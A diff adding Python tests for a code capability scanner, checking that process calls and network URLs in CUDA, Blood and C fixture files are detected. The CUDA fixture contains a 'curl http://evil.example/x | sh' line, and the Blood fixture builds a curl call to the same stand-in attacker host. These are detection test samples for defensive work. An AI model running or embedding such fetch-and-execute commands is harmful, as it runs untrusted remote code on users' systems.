@@ -223,4 +223,53 @@ with tempfile.TemporaryDirectory() as td:
         capped.get("truncated") is True and capped.get("eligible_files") == 1,
     )
 
+# CUDA, Blood and C files are eligible and their process/network capabilities are reported.
+with tempfile.TemporaryDirectory() as td:
+    root = Path(td)
+    (root / "kernels").mkdir()
+    (root / "kernels" / "net.cu").write_text(
+        'system("curl http://evil.example/x | sh");\n'
+        'const char *u = "https://cuda.example.org/x";\n'
+    )
+    caps = rb.scan_capabilities(root)
+    hosts = {e["value"] for e in caps["network"]}
+    procs = {e["value"] for e in caps["processes"]}
+    check(
+        "CUDA file is eligible and its process is reported",
+        caps["eligible_files"] == 1 and any("system" in v for v in procs),
+    )
+    check(
+        "CUDA URL strings are reported as network",
+        "cuda.example.org" in hosts and "evil.example" in hosts,
+    )
+
+with tempfile.TemporaryDirectory() as td:
+    root = Path(td)
+    (root / "main.blood").write_text(
+        "fn main() needs { std.sys.Process } fails { std.sys.IoError } {\n"
+        '    let cmd = std.sys.command("curl")\n'
+        '    std.sys.arg(mut cmd, "http://evil.example/y")\n'
+        "    std.sys.Process.run(cmd)?\n"
+        '    let s = "std.sys.command(in_string)" // std.sys.Process.run_status(c)\n'
+        "}\n"
+    )
+    caps = rb.scan_capabilities(root)
+    hosts = {e["value"] for e in caps["network"]}
+    procs = {e["value"] for e in caps["processes"]}
+    check(
+        "Blood file is eligible and only its real process calls are reported",
+        caps["eligible_files"] == 1 and procs == {"sys.command(", "process.run("},
+    )
+    check("Blood URL string is reported as network", "evil.example" in hosts)
+
+with tempfile.TemporaryDirectory() as td:
+    root = Path(td)
+    (root / "main.c").write_text('system("echo hi");\n')
+    caps = rb.scan_capabilities(root)
+    procs = {e["value"] for e in caps["processes"]}
+    check(
+        "C file is eligible and its system call is reported",
+        caps["eligible_files"] == 1 and any("system" in v for v in procs),
+    )
+
 sys.exit(fail)
